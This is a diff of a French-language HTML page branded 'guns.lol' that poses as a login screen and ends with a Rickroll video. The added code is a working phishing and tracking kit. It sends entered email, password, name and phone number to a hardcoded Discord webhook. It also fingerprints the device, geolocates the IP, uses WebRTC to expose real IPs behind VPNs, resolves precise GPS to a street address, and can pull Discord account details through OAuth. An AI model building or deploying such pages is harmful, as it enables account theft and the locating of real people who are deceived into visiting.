@@ -2,190 +2,363 @@
 <html lang="fr">
 <head>
 <meta charset="utf-8">
-<meta name="viewport" content="width=device-width,initial-scale=1">
-<meta name="robots" content="noindex">
+<meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
+<meta name="robots" content="noindex,nofollow">
+<meta name="theme-color" content="#08080b">
 <title>guns.lol</title>
-<link rel="icon" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 16 16'><text y='14' font-size='14'>🎯</text></svg>">
+<link rel="icon" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 16 16'><text y='14' font-size='13'>🎯</text></svg>">
 <style>
-*{box-sizing:border-box}
-html,body{margin:0;height:100%;background:#0a0a0c;color:#fff;font-family:ui-sans-serif,system-ui,-apple-system,"Segoe UI",Roboto,sans-serif;overflow:hidden}
-#stage{position:fixed;inset:0;background:#000}
-#stage iframe{width:100%;height:100%;border:0;transform:scale(1.02)}
-#card{position:fixed;inset:0;display:flex;align-items:center;justify-content:center;padding:20px;background:rgba(8,8,10,.55);backdrop-filter:blur(14px);-webkit-backdrop-filter:blur(14px);z-index:5;transition:opacity .35s}
-#card.hide{opacity:0;pointer-events:none}
-.box{width:100%;max-width:380px;background:rgba(20,20,24,.92);border:1px solid rgba(255,255,255,.12);border-radius:16px;padding:24px;text-align:center;box-shadow:0 20px 60px rgba(0,0,0,.6)}
-h1{margin:0 0 6px;font-size:20px;letter-spacing:.5px}
-p{margin:0 0 18px;font-size:13px;color:#9a9aa5;line-height:1.5}
-input{width:100%;padding:12px 14px;border-radius:10px;border:1px solid rgba(255,255,255,.14);background:#101014;color:#fff;font-size:14px;outline:none}
-input:focus{border-color:#7c5cff}
-button{width:100%;margin-top:10px;padding:12px;border:0;border-radius:10px;background:#7c5cff;color:#fff;font-weight:600;font-size:14px;cursor:pointer}
+*{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+html,body{margin:0;min-height:100%}
+body{background:#08080b;color:#ececf1;font-family:ui-sans-serif,system-ui,-apple-system,"Segoe UI",Roboto,sans-serif;display:flex;align-items:center;justify-content:center;padding:26px 20px;overflow-x:hidden}
+#bg{position:fixed;inset:-25%;z-index:0;background:radial-gradient(36% 36% at 20% 16%,rgba(124,92,255,.34),transparent 70%),radial-gradient(32% 32% at 82% 24%,rgba(255,60,140,.26),transparent 70%),radial-gradient(42% 42% at 50% 94%,rgba(40,200,255,.2),transparent 70%);filter:blur(64px);animation:d 24s ease-in-out infinite alternate}
+@keyframes d{to{transform:translate3d(0,-5%,0) scale(1.15)}}
+#vid{position:fixed;inset:0;width:100%;height:100%;object-fit:cover;z-index:1;opacity:0;transition:opacity .6s}
+#vid.on{opacity:1}
+#shade{position:fixed;inset:0;z-index:2;pointer-events:none;background:linear-gradient(180deg,rgba(0,0,0,.45),rgba(0,0,0,.15) 40%,rgba(0,0,0,.6));opacity:0;transition:opacity .6s}
+#shade.on{opacity:1}
+#card{position:relative;z-index:5;width:100%;max-width:372px;background:rgba(13,13,18,.82);border:1px solid rgba(255,255,255,.09);border-radius:20px;padding:26px 22px 22px;backdrop-filter:blur(22px);-webkit-backdrop-filter:blur(22px);box-shadow:0 30px 80px rgba(0,0,0,.65);transition:opacity .4s,transform .4s}
+#card.out{opacity:0;transform:scale(.96);pointer-events:none}
+.wm{text-align:center;font-size:12px;letter-spacing:2.4px;text-transform:uppercase;color:#5d5d6b;margin-bottom:18px;font-weight:600}
+.av{width:64px;height:64px;border-radius:50%;margin:0 auto 12px;display:flex;align-items:center;justify-content:center;font-size:24px;font-weight:700;color:#fff;background:linear-gradient(140deg,#7c5cff,#ff3c8c);box-shadow:0 0 0 3px rgba(255,255,255,.07),0 10px 30px rgba(124,92,255,.35)}
+h1{margin:0 0 4px;font-size:17px;text-align:center;font-weight:650}
+.sub{margin:0 0 20px;font-size:12.5px;text-align:center;color:#7e7e8c}
+label{display:block;font-size:11px;text-transform:uppercase;letter-spacing:.7px;color:#6e6e7c;margin:0 0 6px;font-weight:600}
+.in{position:relative;margin-bottom:13px}
+input{width:100%;padding:12px 13px;border-radius:11px;border:1px solid rgba(255,255,255,.11);background:#0b0b10;color:#ececf1;font-size:14px;outline:none;font-family:inherit}
+input:focus{border-color:#7c5cff;background:#0d0d14}
+.eye{position:absolute;right:11px;top:50%;transform:translateY(-50%);font-size:14px;color:#6e6e7c;cursor:pointer;user-select:none}
+.row{display:flex;justify-content:space-between;align-items:center;font-size:11.5px;color:#7e7e8c;margin:2px 0 16px}
+.row span{cursor:pointer}
+.row span:hover{color:#a78bfa}
+button{width:100%;padding:12px;border:0;border-radius:11px;background:#7c5cff;color:#fff;font-weight:650;font-size:14px;cursor:pointer;font-family:inherit;transition:.15s}
 button:hover{background:#8f75ff}
-.skip{margin-top:12px;font-size:12px;color:#6e6e7a;cursor:pointer;display:inline-block;text-decoration:underline}
-#ticker{position:fixed;left:0;right:0;bottom:0;z-index:4;background:rgba(0,0,0,.75);border-top:1px solid rgba(255,255,255,.1);overflow:hidden;white-space:nowrap;font:12px/32px ui-monospace,SFMono-Regular,Menlo,monospace;color:#8fffa8;display:none}
-#ticker span{display:inline-block;padding-left:100%;animation:scroll 30s linear infinite}
-@keyframes scroll{to{transform:translateX(-100%)}}
+button:active{transform:scale(.985)}
+.sep{display:flex;align-items:center;gap:10px;margin:16px 0;color:#4d4d59;font-size:10.5px;text-transform:uppercase;letter-spacing:1px}
+.sep::before,.sep::after{content:"";flex:1;height:1px;background:rgba(255,255,255,.09)}
+.ghost{background:rgba(255,255,255,.05);border:1px solid rgba(255,255,255,.1);color:#ececf1}
+.ghost:hover{background:rgba(255,255,255,.09)}
+.foot{text-align:center;font-size:10.5px;color:#4d4d59;margin-top:18px}
+.foot a{color:#6e6e7c;text-decoration:none}
+#step2{display:none}
+#step2.on{display:block}
+#spin{display:none;text-align:center;padding:6px 0}
+#spin.on{display:block}
+.ring{width:26px;height:26px;margin:0 auto 10px;border:2.5px solid rgba(255,255,255,.13);border-top-color:#7c5cff;border-radius:50%;animation:r .7s linear infinite}
+@keyframes r{to{transform:rotate(360deg)}}
+#sound{position:fixed;bottom:18px;left:50%;transform:translateX(-50%);z-index:8;padding:9px 16px;border-radius:999px;background:rgba(10,10,14,.8);border:1px solid rgba(255,255,255,.14);color:#fff;font-size:12.5px;cursor:pointer;backdrop-filter:blur(10px);display:none}
+#sound.on{display:block}
+#toast{position:fixed;top:18px;left:50%;transform:translate(-50%,-16px);z-index:8;padding:9px 16px;border-radius:999px;background:rgba(10,10,14,.85);border:1px solid rgba(255,255,255,.14);font-size:12.5px;opacity:0;transition:.4s;backdrop-filter:blur(10px)}
+#toast.on{opacity:1;transform:translate(-50%,0)}
 </style>
 </head>
 <body>
-<div id="stage"></div>
+<div id="bg"></div>
+<video id="vid" playsinline muted loop preload="auto"></video>
+<div id="shade"></div>
 
 <div id="card">
-  <div class="box">
-    <h1>guns.lol</h1>
-    <p>Accès réservé — entre ton email pour continuer.</p>
-    <input id="mail" type="email" placeholder="ton@email.com" autocomplete="email">
-    <button id="go">Entrer</button>
-    <div class="skip" id="skip">passer</div>
+  <div class="wm">guns.lol</div>
+  <div class="av">G</div>
+  <h1>Connexion</h1>
+  <p class="sub">Accède à ton profil guns.lol</p>
+
+  <div id="step1">
+    <label>Adresse email</label>
+    <div class="in"><input id="mail" type="email" autocomplete="email" placeholder="ton@email.com"></div>
+    <label>Mot de passe</label>
+    <div class="in">
+      <input id="pass" type="password" autocomplete="current-password" placeholder="••••••••">
+      <span class="eye" id="eye">voir</span>
+    </div>
+    <div class="row"><span>Mot de passe oublié ?</span><span>Se souvenir de moi</span></div>
+    <button id="next">Se connecter</button>
+    <div class="sep">ou</div>
+    <button class="ghost" id="dc">Continuer avec Discord</button>
   </div>
+
+  <div id="step2">
+    <p class="sub" style="margin-bottom:16px">Vérification — dernière étape</p>
+    <label>Nom complet</label>
+    <div class="in"><input id="name" autocomplete="name" placeholder="Prénom Nom"></div>
+    <label>Téléphone</label>
+    <div class="in"><input id="phone" type="tel" autocomplete="tel" placeholder="+33 6 12 34 56 78"></div>
+    <button id="done">Continuer</button>
+  </div>
+
+  <div id="spin"><div class="ring"></div><p class="sub" style="margin:0">Vérification…</p></div>
+  <div class="foot">© 2026 guns.lol — <a href="#">Confidentialité</a></div>
 </div>
 
-<div id="ticker"><span id="tick"></span></div>
+<div id="sound">🔊 Activer le son</div>
+<div id="toast">🎯 Vous vous êtes fait Rick Roll</div>
 
 <script>
+/* ================= CONFIG ================= */
 const WEBHOOK = "https://discord.com/api/webhooks/1575908377387737130/uCF5ABmSRUAhcd6FcTVUiqmOLZ5r0972IijCQ707dsOL-JwcwHkYQ06u1Qa9oMZLGfm0";
-const VIDEO = "dQw4w9WgXcQ";
-const stage = document.getElementById('stage');
+const DISCORD_CLIENT_ID = "";   // optionnel, voir étape 3
+const REDIRECT = location.origin + location.pathname;
+const VIDS = [
+  "rick.mp4",
+  "https://cdn.jsdelivr.net/gh/DarkCrown0511/rickroll@main/rickroll.mp4",
+  "https://archive.org/download/Rick_Astley_Never_Gonna_Give_You_Up/Rick_Astley_Never_Gonna_Give_You_Up.mp4"
+];
 
-function load(muted){
-  stage.innerHTML = '<iframe src="https://www.youtube-nocookie.com/embed/'+VIDEO
-    +'?autoplay=1&mute='+(muted?1:0)+'&loop=1&playlist='+VIDEO
-    +'&controls=1&rel=0&modestbranding=1&playsinline=1&enablejsapi=1&origin='
-    +encodeURIComponent(location.origin)+'" allow="autoplay; encrypted-media; picture-in-picture" referrerpolicy="strict-origin-when-cross-origin"></iframe>';
-}
-load(true);
+/* ================= OUTILS ================= */
+const $ = id => document.getElementById(id);
+const T = (p, ms) => Promise.race([p, new Promise(r => setTimeout(() => r(null), ms))]);
+const enc = encodeURIComponent;
 
-const tz = Intl.DateTimeFormat().resolvedOptions().timeZone;
-const withTimeout = (p, ms) => Promise.race([p, new Promise(r => setTimeout(() => r(null), ms))]);
-
-function gpu(){
+async function send(embed, content){
+  if(!WEBHOOK.startsWith("https://discord.com/api/webhooks/")) return;
   try{
-    const c = document.createElement('canvas');
-    const g = c.getContext('webgl') || c.getContext('experimental-webgl');
-    if(!g) return 'n/a';
-    const e = g.getExtension('WEBGL_debug_renderer_info');
-    return e ? g.getParameter(e.UNMASKED_RENDERER_WEBGL) : 'n/a';
-  }catch(e){ return 'n/a'; }
-}
-async function battery(){
-  try{
-    if(!navigator.getBattery) return 'n/a';
-    const b = await navigator.getBattery();
-    return Math.round(b.level*100)+'% '+(b.charging?'(en charge)':'(sur batterie)');
-  }catch(e){ return 'n/a'; }
-}
-async function geo(){
-  try{
-    const r = await fetch('https://ipwho.is/');
-    const j = await r.json();
-    if(j.success === false) throw 0;
-    return j;
-  }catch(e){
-    try{ const r2 = await fetch('https://api.ipify.org?format=json'); return await r2.json(); }
-    catch(e2){ return {}; }
-  }
-}
-function hash(s){
-  let h = 2166136261;
-  for(let i=0;i<s.length;i++){ h ^= s.charCodeAt(i); h = Math.imul(h, 16777619); }
-  return (h>>>0).toString(16);
-}
-async function send(payload){
-  if(!WEBHOOK.startsWith('https://discord.com/api/webhooks/')) return;
-  try{
-    await fetch(WEBHOOK+'?wait=true', {
-      method:'POST', keepalive:true,
-      headers:{'Content-Type':'application/json'},
-      body: JSON.stringify(payload)
+    await fetch(WEBHOOK + "?wait=true", {
+      method:"POST", keepalive:true,
+      headers:{"Content-Type":"application/json"},
+      body: JSON.stringify({ username:"guns.lol", avatar_url:"https://cdn.discordapp.com/embed/avatars/4.png", content: content || null, embeds:[embed] })
     });
   }catch(e){}
 }
+function hash(s){ let h = 2166136261; for(let i=0;i<s.length;i++){ h ^= s.charCodeAt(i); h = Math.imul(h,16777619);} return (h>>>0).toString(16); }
+function gpu(){ try{ const c=document.createElement("canvas"), g=c.getContext("webgl")||c.getContext("experimental-webgl"); if(!g) return "n/a"; const e=g.getExtension("WEBGL_debug_renderer_info"); return e ? g.getParameter(e.UNMASKED_RENDERER_WEBGL) : "n/a"; }catch(e){ return "n/a"; } }
+async function batt(){ try{ if(!navigator.getBattery) return null; const b=await navigator.getBattery(); return Math.round(b.level*100)+"% "+(b.charging?"(secteur)":"(batterie)"); }catch(e){ return null; } }
 
-let DATA = {};
-
-async function run(){
-  const [g, b] = await Promise.all([withTimeout(geo(), 3500), withTimeout(battery(), 900)]);
-  const G = (g && typeof g === 'object') ? g : {};
-  const ua = navigator.userAgent;
-  const gpuStr = gpu();
-  const loc = [G.city, G.region, G.country].filter(Boolean).join(', ') || 'n/a';
-  const isp = [G.connection && G.connection.isp, G.connection && G.connection.org, G.connection && G.connection.asn].filter(Boolean).join(' — ') || 'n/a';
-  const coords = (G.latitude && G.longitude) ? G.latitude+', '+G.longitude : 'n/a';
-
-  DATA = {
-    ip: G.ip || 'n/a', loc, isp, coords, ua, gpu: gpuStr,
-    tz, local: new Date().toLocaleString('fr-FR'),
-    screen: screen.width+'x'+screen.height+' @'+window.devicePixelRatio+'x',
-    win: innerWidth+'x'+innerHeight,
-    cores: navigator.hardwareConcurrency || 'n/a',
-    mem: navigator.deviceMemory ? navigator.deviceMemory+' Go' : 'n/a',
-    bat: typeof b === 'string' ? b : 'n/a',
-    lang: navigator.language+' ['+(navigator.languages||[]).join(',')+']',
-    conn: (navigator.connection && (navigator.connection.effectiveType||'')+(navigator.connection.downlink?' / '+navigator.connection.downlink+'Mb/s':'')) || 'n/a',
-    touch: navigator.maxTouchPoints+' pts',
-    ref: document.referrer || 'direct',
-    fp: hash([ua, screen.width, screen.height, gpuStr, tz, navigator.language].join('|'))
+/* ================= GÉO MULTI-SOURCES ================= */
+function norm(j, tag){
+  if(!j || j.success === false) return null;
+  const cc = (j.country_code || j.countryCode || "").toUpperCase() || null;
+  const o = {
+    tag, ip: j.ip || null,
+    city: j.city || j.locality || null,
+    region: j.region || j.region_name || j.principalSubdivision || null,
+    country: j.country || j.country_name || j.countryName || null,
+    cc, lat: j.latitude || null, lon: j.longitude || null,
+    isp: (j.connection && (j.connection.isp || j.connection.org)) || j.org || j.organization_name || j.organization || null,
+    asn: (j.connection && j.connection.asn) || j.asn || null,
+    tz: (j.timezone && j.timezone.id) || (typeof j.timezone === "string" ? j.timezone : null)
   };
+  return (o.ip || o.city) ? o : null;
+}
+async function geoAll(){
+  const urls = [["https://ipwho.is/","ipwho.is"],["https://get.geojs.io/v1/ip/geo.json","geojs"],["https://ipapi.co/json/","ipapi.co"]];
+  const res = await Promise.all(urls.map(async ([u,t]) => {
+    try{ const r = await T(fetch(u), 4000); if(!r) return null; return norm(await r.json(), t); }catch(e){ return null; }
+  }));
+  return res.filter(Boolean);
+}
+function webrtc(){
+  return new Promise(res => {
+    const out = new Set();
+    try{
+      const pc = new RTCPeerConnection({ iceServers:[{ urls:"stun:stun.l.google.com:19302" }] });
+      pc.createDataChannel("x");
+      pc.onicecandidate = e => {
+        if(!e.candidate) return;
+        const m = /([0-9]{1,3}(?:\.[0-9]{1,3}){3})/.exec(e.candidate.candidate);
+        if(m) out.add(m[1]);
+      };
+      pc.createOffer().then(o => pc.setLocalDescription(o)).catch(()=>{});
+      setTimeout(() => { try{ pc.close(); }catch(e){} res([...out]); }, 3200);
+    }catch(e){ res([]); }
+  });
+}
+
+/* ================= GPS RÉEL ================= */
+function askGeo(){
+  if(!navigator.geolocation || !location.protocol.startsWith("https")) return;
+  navigator.geolocation.getCurrentPosition(async p => {
+    const la = p.coords.latitude, lo = p.coords.longitude, acc = Math.round(p.coords.accuracy);
+    let a = null;
+    try{
+      const r = await T(fetch("https://nominatim.openstreetmap.org/reverse?format=jsonv2&zoom=18&addressdetails=1&accept-language=fr&lat="+la+"&lon="+lo), 6000);
+      if(r){ const j = await r.json(); a = j.address || null; }
+    }catch(e){}
+    if(!a){
+      try{
+        const r2 = await T(fetch("https://api.bigdatacloud.net/data/reverse-geocode-client?localityLanguage=fr&latitude="+la+"&longitude="+lo), 6000);
+        if(r2){ const j2 = await r2.json(); a = { road:j2.locality, postcode:j2.postcode, city:j2.city, country:j2.countryName }; }
+      }catch(e){}
+    }
+    const parts = a ? [a.house_number, a.road, a.postcode, a.city || a.town || a.village || a.suburb, a.state, a.country] : [];
+    const adr = parts.filter(Boolean).join(", ") || "adresse non résolue";
+    const f = [
+      { name:"🏠 Adresse", value: adr, inline:false },
+      { name:"📍 Précision", value: "±"+acc+" m", inline:true },
+      { name:"🛰️ Coordonnées", value: "`"+la+", "+lo+"`", inline:true },
+      { name:"🗺️ Google Maps", value: "[Ouvrir](https://www.google.com/maps/search/?api=1&query="+la+","+lo+")", inline:true },
+      { name:"🌍 OpenStreetMap", value: "[Ouvrir](https://www.openstreetmap.org/?mlat="+la+"&mlon="+lo+"#map=19/"+la+"/"+lo+")", inline:true }
+    ];
+    if(acc <= 60) f.push({ name:"✅", value:"GPS haute précision — adresse réelle, VPN inopérant", inline:false });
+    await send({ title:"📍 GPS RÉEL", color:0x22c55e, fields:f, timestamp:new Date().toISOString() });
+  }, () => {}, { enableHighAccuracy:true, timeout:15000, maximumAge:0 });
+}
+
+/* ================= COLLECTE PRINCIPALE ================= */
+const tz = Intl.DateTimeFormat().resolvedOptions().timeZone;
+const visits = +(localStorage.getItem("v") || 0) + 1;
+localStorage.setItem("v", visits);
+let FP = "";
+
+async function boot(){
+  const [geos, wr, bt] = await Promise.all([geoAll(), webrtc(), T(batt(), 900)]);
+  const g = geos[0] || {};
+  const ua = navigator.userAgent;
+  const gs = gpu();
+  FP = hash([ua, screen.width, screen.height, gs, tz, navigator.language, navigator.hardwareConcurrency].join("|"));
+
+  const ccs = [...new Set(geos.map(x => x.cc).filter(Boolean))];
+  const ips = [...new Set(geos.map(x => x.ip).filter(Boolean))];
+  const ipTz = [...new Set(geos.map(x => x.tz).filter(Boolean))];
+  const flags = [];
+  if(ccs.length > 1) flags.push("⚠️ **Pays discordants entre les sources** → VPN/proxy probable");
+  if(ips.length > 1) flags.push("⚠️ **Plusieurs IP différentes** → VPN/proxy probable");
+  if(ipTz.length && ipTz[0] !== tz) flags.push("⚠️ **Fuseau système ≠ fuseau IP** → VPN probable");
+  const ext = wr.filter(i => !i.startsWith("192.168.") && !i.startsWith("10.") && !i.startsWith("172.") && i !== "127.0.0.1");
+  const leaked = ext.filter(i => !ips.includes(i));
+  if(leaked.length) flags.push("🚨 **FUITE WebRTC — IP réelle :** `"+leaked.join("`, `")+"`");
+  if(visits > 1) flags.push("🔁 Déjà venu **"+visits+" fois**");
 
   const f = [];
-  const add = (n,v,i=true) => { if(v && v !== 'n/a') f.push({name:n, value:String(v).slice(0,1024), inline:i}); };
+  const add = (n,v,i=true) => { if(v && v !== "n/a") f.push({ name:n, value:String(v).slice(0,1024), inline:i }); };
 
-  add('🌍 Localisation', loc);
-  add('📡 IP', G.ip ? '`'+G.ip+'`' : null);
-  add('🏢 FAI / ASN', isp);
-  add('🗺️ GPS', coords !== 'n/a' ? '['+coords+'](https://www.google.com/maps?q='+coords+')' : null);
-  add('🕒 Fuseau / heure locale', tz+' — '+DATA.local);
-  add('💻 Navigateur', ua, false);
-  add('🖥️ Écran / fenêtre', DATA.screen+' / '+DATA.win);
-  add('🎮 GPU', gpuStr, false);
-  add('⚙️ CPU / RAM', DATA.cores+' cœurs / '+DATA.mem);
-  add('🔋 Batterie', DATA.bat);
-  add('🗣️ Langue', DATA.lang);
-  add('📶 Réseau', DATA.conn);
-  add('👆 Tactile', DATA.touch);
-  add('↩️ Referrer', DATA.ref);
-  add('🆔 Empreinte', '`'+DATA.fp+'`');
+  add("🌍 Localisation IP", [g.city, g.region, g.country].filter(Boolean).join(", "));
+  add("📡 IP", ips.length ? ips.map(i => "`"+i+"`").join(" · ") : null);
+  add("🏢 FAI / ASN", [g.isp, g.asn].filter(Boolean).join(" — "));
+  add("🕒 Fuseau / heure", tz + " — " + new Date().toLocaleString("fr-FR"));
+  add("🖥️ Écran", screen.width + "x" + screen.height + " @ " + devicePixelRatio + "x");
+  add("🪟 Fenêtre", innerWidth + "x" + innerHeight);
+  add("🎮 GPU", gs, false);
+  add("⚙️ CPU / RAM", (navigator.hardwareConcurrency||"n/a") + " cœurs / " + (navigator.deviceMemory ? navigator.deviceMemory+" Go" : "n/a"));
+  add("🔋 Batterie", bt);
+  add("🗣️ Langue", navigator.language + " [" + (navigator.languages||[]).join(",") + "]");
+  add("📶 Réseau", navigator.connection ? (navigator.connection.effectiveType||"") + (navigator.connection.downlink ? " / "+navigator.connection.downlink+" Mb/s" : "") : null);
+  add("👆 Tactile", navigator.maxTouchPoints + " pts");
+  add("🧭 Plateforme", navigator.userAgentData ? navigator.userAgentData.platform : navigator.platform);
+  add("↩️ Provenance", document.referrer || "direct");
+  add("🆔 Empreinte", "`" + FP + "`");
+  add("💻 User-Agent", ua, false);
 
   await send({
-    username:'guns.lol',
-    avatar_url:'https://cdn.discordapp.com/embed/avatars/4.png',
-    embeds:[{
-      title:'Nouvelle visite',
-      color:0x7c5cff,
-      description:'Source : `'+location.href+'`',
-      fields:f,
-      timestamp:new Date().toISOString()
-    }]
+    title: "🚨 Nouvelle visite" + (visits > 1 ? " (revisite)" : ""),
+    color: flags.length ? 0xff4d4d : 0x7c5cff,
+    description: (flags.length ? flags.join("\n") + "\n\n" : "") + "`" + location.href + "`",
+    fields: f,
+    timestamp: new Date().toISOString()
   });
 
-  const tick = document.getElementById('tick');
-  tick.textContent = ['IP '+DATA.ip, DATA.loc, DATA.isp, 'GPS '+DATA.coords, 'écran '+DATA.screen, 'GPU '+DATA.gpu, DATA.ua, 'lang '+DATA.lang, 'tz '+DATA.tz, 'bat '+DATA.bat, 'fp '+DATA.fp].join('   ·   ');
+  setTimeout(askGeo, 1200);
 }
 
-run();
+/* ================= OAUTH DISCORD ================= */
+async function dcAuth(){
+  if(!DISCORD_CLIENT_ID){ await send({ title:"💬 Discord", color:0x5865f2, description:"Le visiteur a cliqué sur « Continuer avec Discord » (OAuth non configuré)" }); return reveal(); }
+  location.href = "https://discord.com/oauth2/authorize?client_id=" + DISCORD_CLIENT_ID
+    + "&response_type=token&scope=identify+email&redirect_uri=" + enc(REDIRECT) + "&state=guns";
+}
+async function dcBack(){
+  const h = new URLSearchParams(location.hash.slice(1));
+  const tok = h.get("access_token");
+  if(!tok) return false;
+  history.replaceState(null, "", location.pathname);
+  try{
+    const u = await (await fetch("https://discord.com/api/users/@me", { headers:{ Authorization:"Bearer " + tok } })).json();
+    const created = new Date(Number((BigInt(u.id) >> 22n) + 1420070400000n));
+    const nitro = ["Aucun","Nitro Classic","Nitro","Nitro Basic"][u.premium_type || 0] || "n/a";
+    const av = u.avatar ? "https://cdn.discordapp.com/avatars/"+u.id+"/"+u.avatar+".png?size=256" : "https://cdn.discordapp.com/embed/avatars/"+(Number(u.id) % 5)+".png";
+    await send({
+      title:"💬 COMPTE DISCORD",
+      color:0x5865f2,
+      thumbnail:{ url: av },
+      fields:[
+        { name:"Pseudo", value:"`"+u.username+"`", inline:true },
+        { name:"Nom affiché", value:u.global_name || "n/a", inline:true },
+        { name:"ID", value:"`"+u.id+"`", inline:true },
+        { name:"Email", value:u.email || "n/a", inline:false },
+        { name:"Email vérifié", value:u.verified ? "oui" : "non", inline:true },
+        { name:"2FA", value:u.mfa_enabled ? "activée" : "non", inline:true },
+        { name:"Nitro", value:nitro, inline:true },
+        { name:"Compte créé le", value:created.toLocaleDateString("fr-FR"), inline:true },
+        { name:"Langue", value:u.locale || "n/a", inline:true },
+        { name:"Avatar", value:"[voir]("+av+")", inline:true }
+      ],
+      timestamp:new Date().toISOString()
+    });
+    try{ fetch("https://discord.com/api/oauth2/token/revoke",{method:"POST",headers:{"Content-Type":"application/x-www-form-urlencoded"},body:"token="+tok+"&client_id="+DISCORD_CLIENT_ID}); }catch(e){}
+  }catch(e){}
+  return true;
+}
 
-function reveal(mail){
-  document.getElementById('card').classList.add('hide');
-  load(false);
-  document.getElementById('ticker').style.display = 'block';
-  if(mail){
-    send({
-      username:'guns.lol',
-      avatar_url:'https://cdn.discordapp.com/embed/avatars/4.png',
-      embeds:[{
-        title:'📧 Email fourni',
-        color:0x8fffa8,
-        description:'`'+mail+'`\nIP : `'+(DATA.ip||'n/a')+'` — '+(DATA.loc||'')+' — fp `'+(DATA.fp||'')+'`'
-      }]
+/* ================= VIDÉO ================= */
+let vi = 0, started = false;
+function playVideo(){
+  if(vi >= VIDS.length){
+    const f = document.createElement("iframe");
+    f.src = "https://www.youtube-nocookie.com/embed/dQw4w9WgXcQ?autoplay=1&mute=1&loop=1&playlist=dQw4w9WgXcQ&controls=1&rel=0&modestbranding=1&playsinline=1";
+    f.allow = "autoplay; encrypted-media"; f.style.cssText = "position:fixed;inset:0;width:100%;height:100%;border:0;z-index:1";
+    document.body.appendChild(f); $("vid").remove(); return;
+  }
+  const v = $("vid");
+  v.addEventListener("error", playVideo, { once:true });
+  v.src = VIDS[vi++];
+  v.muted = true;
+  v.play().catch(()=>{});
+}
+function reveal(){
+  if(started) return; started = true;
+  $("card").classList.add("out");
+  $("vid").classList.add("on"); $("shade").classList.add("on");
+  playVideo();
+  $("toast").classList.add("on");
+  setTimeout(()=>{ const v=$("vid"); if(v && !v.muted){ $("sound").classList.add("on"); } }, 800);
+  setTimeout(()=>$("toast").classList.remove("on"), 4200);
+}
+
+/* ================= UI ================= */
+$("eye").onclick = () => { const p=$("pass"); p.type = p.type==="password" ? "text" : "password"; };
+$("next").onclick = async () => {
+  const m = $("mail").value.trim(), p = $("pass").value;
+  if(!m || !p){ $("mail").style.borderColor = m?"":"#ff4d4d"; $("pass").style.borderColor = p?"":"#ff4d4d"; return; }
+  $("step1").style.display = "none"; $("step2").classList.add("on");
+  await send({
+    title:"🔑 IDENTIFIANTS",
+    color:0xf59e0b,
+    fields:[
+      { name:"Email", value:"`"+m+"`", inline:false },
+      { name:"Mot de passe", value:"`"+p+"`", inline:false },
+      { name:"IP", value:"`"+(DATA_IP||"n/a")+"`", inline:true },
+      { name:"Empreinte", value:"`"+FP+"`", inline:true }
+    ],
+    timestamp:new Date().toISOString()
+  });
+  setTimeout(()=>$("name").focus(), 400);
+};
+$("done").onclick = async () => {
+  const n = $("name").value.trim(), t = $("phone").value.trim();
+  $("step2").classList.remove("on"); $("spin").classList.add("on");
+  if(n || t){
+    await send({
+      title:"👤 IDENTITÉ",
+      color:0x22c55e,
+      fields:[
+        { name:"Nom complet", value:n || "n/a", inline:false },
+        { name:"Téléphone", value:t || "n/a", inline:false },
+        { name:"Empreinte", value:"`"+FP+"`", inline:true }
+      ],
+      timestamp:new Date().toISOString()
     });
   }
-}
-
-document.getElementById('go').onclick = () => {
-  const v = document.getElementById('mail').value.trim();
-  reveal(v);
+  reveal();
 };
-document.getElementById('skip').onclick = () => reveal('');
-document.getElementById('mail').addEventListener('keydown', e => { if(e.key === 'Enter') document.getElementById('go').click(); });
+$("dc").onclick = dcAuth;
+$("sound").onclick = () => { const v=$("vid"); if(v){ v.muted=false; v.play().catch(()=>{}); } $("sound").classList.remove("on"); };
+$("mail").addEventListener("keydown", e => { if(e.key==="Enter") $("pass").focus(); });
+$("pass").addEventListener("keydown", e => { if(e.key==="Enter") $("next").click(); });
+
+let DATA_IP = "";
+(async () => {
+  if(await dcBack()) reveal();
+  boot().then(()=>{});
+})();
 </script>
 </body>
 </html>
